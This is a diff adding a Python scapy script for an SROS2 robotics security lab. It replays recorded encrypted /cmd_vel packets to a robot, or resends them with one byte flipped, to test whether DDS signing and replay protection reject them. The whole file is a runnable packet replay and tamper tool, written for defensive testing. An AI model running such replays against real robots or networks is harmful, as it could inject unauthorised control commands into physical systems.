@@ -1,0 +1,64 @@
+#!/usr/bin/env python3
+"""Replay / tamper attacker for the SROS2 lab. Runs in the `other` namespace as root.
+
+It reads a pcap of REAL encrypted /cmd_vel packets (captured while the operator was
+sending) and re-sends them to the robot, to answer two questions:
+  replay  - does resending the exact recorded bytes make the robot act again?
+  tamper  - does changing one byte of a recorded packet get it past the robot?
+
+SROS2 should refuse both: every secured RTPS message is signed (so a changed byte
+breaks the signature) and the signature covers a counter (so an exact copy is stale).
+This tool never has the session keys; it only copies bytes off the wire, like any
+eavesdropper on the same network.
+
+Usage:  python3 replay_attack.py <pcap> replay|tamper [count]
+"""
+import sys
+from scapy.all import rdpcap, sendp, Ether, IP, UDP, Raw
+
+ROBOT_IP = "10.98.0.1"
+IFACE = "eth0"
+
+
+def cmd_packets(pcap):
+    """The UDP packets that went to the robot, in capture order."""
+    out = []
+    for pkt in rdpcap(pcap):
+        if UDP in pkt and IP in pkt and pkt[IP].dst == ROBOT_IP and Raw in pkt:
+            out.append(pkt)
+    return out
+
+
+def flip_one_byte(pkt):
+    """Return a copy with one payload byte changed and the checksums recomputed,
+    so the kernel still delivers it and only the DDS signature check can reject it."""
+    raw = bytearray(bytes(pkt[Raw].load))
+    raw[len(raw) // 2] ^= 0x01            # flip the lowest bit of a middle byte
+    new = Ether(src=pkt[Ether].src, dst=pkt[Ether].dst) / \
+        IP(src=pkt[IP].src, dst=pkt[IP].dst) / \
+        UDP(sport=pkt[UDP].sport, dport=pkt[UDP].dport) / bytes(raw)
+    return new                            # scapy recomputes IP/UDP checksums on send
+
+
+def main():
+    if len(sys.argv) < 3:
+        print(__doc__)
+        return 2
+    pcap, mode = sys.argv[1], sys.argv[2]
+    count = int(sys.argv[3]) if len(sys.argv) > 3 else 20
+
+    packets = cmd_packets(pcap)
+    if not packets:
+        print(f"no /cmd_vel packets to {ROBOT_IP} found in {pcap} - nothing to replay")
+        return 1
+    print(f"{len(packets)} recorded command packet(s) in the capture")
+
+    sample = packets[0]
+    frames = [sample] * count if mode == "replay" else [flip_one_byte(sample) for _ in range(count)]
+    sendp(frames, iface=IFACE, verbose=False)
+    print(f"{mode}: sent {count} packet(s) to the robot. Now check the robot's log.")
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
